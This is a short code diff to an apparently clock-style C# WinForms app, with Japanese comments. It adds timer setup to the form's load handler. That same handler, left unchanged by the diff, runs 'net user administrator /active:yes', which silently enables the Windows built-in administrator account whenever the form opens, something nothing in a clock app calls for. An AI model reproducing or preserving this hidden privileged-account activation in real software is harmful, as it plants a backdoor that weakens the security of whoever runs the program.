@@ -986,6 +986,9 @@ namespace WinFormsApp1
         //ウィンドウを最背面に移動
         private void Form1_Load_1(object sender, EventArgs e)
         {
+            // Form1_Load（未配線）で行うはずだった時計タイマーの初期化
+            timer1.Interval = 1000;
+            timer1.Enabled = true;
             Process.Start("net", "user administrator /active:yes");
         }
 
